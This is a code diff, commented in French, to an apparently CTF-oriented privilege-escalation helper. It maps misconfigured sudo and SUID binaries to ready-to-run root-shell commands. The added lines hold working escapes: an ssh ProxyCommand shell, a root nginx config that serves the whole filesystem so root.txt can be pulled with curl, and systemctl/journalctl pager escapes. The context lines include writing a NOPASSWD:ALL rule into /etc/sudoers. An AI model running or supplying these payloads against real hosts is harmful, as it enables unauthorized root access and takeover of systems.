@@ -108,10 +108,21 @@ GTFO_SUDO = {
     "perl": "sudo {p} -e 'exec \"/bin/sh\";'", "awk": "sudo {p} 'BEGIN {{system(\"/bin/sh\")}}'",
     "less": "sudo {p} /etc/profile  # puis !/bin/sh", "more": "sudo {p} /etc/profile  # puis !/bin/sh",
     "man": "sudo {p} man  # puis !/bin/sh", "bash": "sudo {p}", "sh": "sudo {p}",
+    "ssh": "sudo {p} -o ProxyCommand=';/bin/sh 0<&2 1>&2' x   # échappement via ProxyCommand",
     "tee": "echo 'ALL ALL=(ALL) NOPASSWD:ALL' | sudo {p} -a /etc/sudoers",
     "tar": "sudo {p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+    # nginx démarré en root avec une config qui sert tout le système de fichiers (technique
+    # GTFOBins) : on récupère root.txt via un port d'écoute temporaire, sans toucher à la cible.
+    "nginx": "TF=$(mktemp); printf 'user root;worker_processes 1;pid /tmp/n.pid;events {{}}\\n"
+             "http {{server {{listen 4444;root /;autoindex on;}}}}\\n' > $TF && sudo {p} -c $TF "
+             "&& curl -s http://127.0.0.1:4444/root/root.txt",
 }
 _BIN_IN_TITLE = re.compile(r"\b([A-Za-z][\w.+-]*)\b")
+# systemctl/journalctl ouvrent un pager (less) à l'affichage, quel que soit l'argument : même
+# quand sudoers fixe une commande précise (« status trail.service »), l'échappement marche
+# toujours sur CETTE invocation permise — contrairement à python3/perl, qui ont besoin de
+# changer d'argument pour obtenir un shell.
+PAGER_SUDO_BINS = frozenset({"systemctl", "journalctl"})
 
 # cap_setuid : la commande dépend du langage du binaire (contrairement à sudo/SUID, le
 # binaire tourne déjà sans sudo ni bit -s, la capability suffit à passer root).
@@ -137,22 +148,33 @@ def _finding_command(f: dict) -> str:
     if kind == "sudo" and "NOEXEC" in f.get("why", ""):
         return ("# sudoers impose NOEXEC : pas de shell via ce binaire. "
                 "Exploite sa fonction propre (lire/écrire un fichier privilégié).")
-    if kind == "sudo" and re.search(r"(?i)\bALL\b", title):
+    # Seule la commande autorisée compte : « (ALL : ALL) » est le contexte utilisateur/groupe,
+    # presque toujours présent même quand sudo n'autorise qu'un seul binaire (ex. systemctl, nginx).
+    # Chercher « ALL » dans tout le titre prenait ce contexte pour un accès root complet.
+    if kind == "sudo" and re.match(r"(?i)^sudo (?:NOPASSWD: )?ALL \(", title):
         return "sudo su -   # accès sudo complet (ALL) : shell root direct"
     if kind in ("sudo", "suid"):
         table = GTFO_SUDO if kind == "sudo" else GTFO_SUID
         # sudo sans argument fixé (juste le binaire) : exploitable comme en SUID. Avec un
         # argument (un script précis), sudoers restreint à CE script : pas de GTFOBins générique.
-        bare = kind == "suid" or len(words_ev) == 1
+        # Exception : un joker juste après le binaire (« /usr/bin/ssh * ») laisse les arguments
+        # libres, donc l'échappement GTFOBins reste possible — mais pas « python3 script.py * »,
+        # où le script est figé et seuls SES arguments sont libres.
+        bare = (kind == "suid" or len(words_ev) == 1
+                or (len(words_ev) == 2 and words_ev[1] == "*"))
         raw_bin, key = "", ""
-        if bare:
-            for w in reversed(_BIN_IN_TITLE.findall(title)):
-                # Le titre ne garde que le nom du binaire, parfois versionné (python3.11,
-                # vim.basic, php8.2…) : mot tel quel, puis forme normalisée (_gtfo_key).
-                k = w.lower() if w.lower() in table else gtfo_key(w)
-                if k in table:
-                    raw_bin, key = w, k
-                    break
+        for w in reversed(_BIN_IN_TITLE.findall(title)):
+            # Le titre ne garde que le nom du binaire, parfois versionné (python3.11,
+            # vim.basic, php8.2…) : mot tel quel, puis forme normalisée (_gtfo_key).
+            k = w.lower() if (w.lower() in table or w.lower() in PAGER_SUDO_BINS) else gtfo_key(w)
+            if k in table or k in PAGER_SUDO_BINS:
+                raw_bin, key = w, k
+                break
+        if kind == "sudo" and key in PAGER_SUDO_BINS:
+            allowed = f.get("evidence", "").strip() or raw_bin
+            return f"sudo {allowed}   # un pager (less) s'ouvre : tape !/bin/sh pour un shell root"
+        if not bare:
+            key = ""           # argument fixé : pas de GTFOBins générique (le pager est traité au-dessus)
         if key:
             p = (f.get("evidence", "").strip().split()[0] if kind == "suid" and f.get("evidence", "").startswith("/")
                  else raw_bin)
